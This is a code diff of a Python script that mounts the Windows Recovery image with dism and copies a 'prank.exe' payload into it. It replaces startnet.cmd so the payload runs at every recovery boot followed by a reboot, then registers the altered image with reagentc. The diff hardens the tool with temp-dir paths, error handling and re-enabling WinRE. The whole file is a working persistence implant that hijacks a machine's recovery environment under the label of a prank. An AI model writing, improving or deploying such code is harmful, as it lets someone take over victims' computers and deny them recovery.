@@ -1,55 +1,67 @@
 import os
+import time
 import shutil
+import tempfile
 import subprocess
-import sys
+
+LOG = os.path.join(tempfile.gettempdir(), "prank_log.txt")
 
 def log(msg):
     try:
-        with open(r"C:\prank_log.txt", "a") as f:
-            f.write(msg + "\n")
+        with open(LOG, "a", encoding="utf-8") as f:
+            f.write(f"[{time.strftime('%H:%M:%S')}] {msg}\n")
     except Exception:
         pass
 
 def run(cmd):
-    log("RUN: " + cmd)
-    r = subprocess.run(cmd, shell=True, capture_output=True, text=True)
-    log("RC=%d OUT=%s ERR=%s" % (r.returncode, r.stdout[:500], r.stderr[:500]))
-    return r.returncode
+    try:
+        log("RUN: " + cmd)
+        r = subprocess.run(cmd, shell=True, capture_output=True, text=True)
+        out = (r.stdout or "")[:500]
+        err = (r.stderr or "")[:500]
+        log(f"RC={r.returncode} OUT={out} ERR={err}")
+        return r.returncode
+    except Exception as e:
+        log(f"RUN EXC: {e}")
+        return -1
 
 def patch_winre(payload_dir):
-    """payload_dir — папка со standalone-сборкой prank.exe + assets"""
     winre = r"C:\Windows\System32\Recovery\Winre.wim"
     if not os.path.exists(winre):
         log("Winre.wim not found")
         return False
 
-    work = r"C:\winre_work"
+    work = os.path.join(tempfile.gettempdir(), "winre_work")
     mount = os.path.join(work, "mount")
+    scratch = os.path.join(work, "scratch")
     if os.path.exists(work):
         shutil.rmtree(work, ignore_errors=True)
     os.makedirs(mount, exist_ok=True)
+    os.makedirs(scratch, exist_ok=True)
 
-    # копируем оригинал
     orig_copy = os.path.join(work, "Winre.wim")
-    shutil.copy2(winre, orig_copy)
+    try:
+        shutil.copy2(winre, orig_copy)
+    except Exception as e:
+        log(f"copy wim FAIL: {e}")
+        return False
 
-    # mount
-    if run(f'dism /Mount-Image /ImageFile:"{orig_copy}" /Index:1 /MountDir:"{mount}"') != 0:
+    if run(f'dism /Mount-Image /ImageFile:"{orig_copy}" /Index:1 /MountDir:"{mount}" /ScratchDir:"{scratch}"') != 0:
         log("mount failed")
         return False
 
+    committed = False
     try:
-        # копируем payload внутрь WIM
         dst = os.path.join(mount, "prank")
         os.makedirs(dst, exist_ok=True)
         for item in os.listdir(payload_dir):
             src = os.path.join(payload_dir, item)
+            d = os.path.join(dst, item)
             if os.path.isdir(src):
-                shutil.copytree(src, os.path.join(dst, item), dirs_exist_ok=True)
+                shutil.copytree(src, d, dirs_exist_ok=True)
             else:
-                shutil.copy2(src, os.path.join(dst, item))
+                shutil.copy2(src, d)
 
-        # подменяем startnet.cmd
         startnet = (
             "@echo off\r\n"
             "wpeinit\r\n"
@@ -58,17 +70,22 @@ def patch_winre(payload_dir):
             "start /wait X:\\prank\\prank.exe --recovery\r\n"
             "shutdown /r /t 0\r\n"
         )
-        with open(os.path.join(mount, r"Windows\System32\startnet.cmd"), "w") as f:
+        startnet_path = os.path.join(mount, r"Windows\System32\startnet.cmd")
+        with open(startnet_path, "w", encoding="utf-8") as f:
             f.write(startnet)
-    finally:
-        # commit
+        log("startnet patched")
+
         if run(f'dism /Unmount-Image /MountDir:"{mount}" /Commit') != 0:
             log("commit failed")
             return False
+        committed = True
+    finally:
+        if not committed:
+            run(f'dism /Unmount-Image /MountDir:"{mount}" /Discard')
 
-    # регистрируем как recovery image
+    run("reagentc /enable")
     if run(f'reagentc /setreimage /path "{orig_copy}" /target C:\\Windows') != 0:
         log("setreimage failed")
         return False
-
+    log("winre patched ok")
     return True
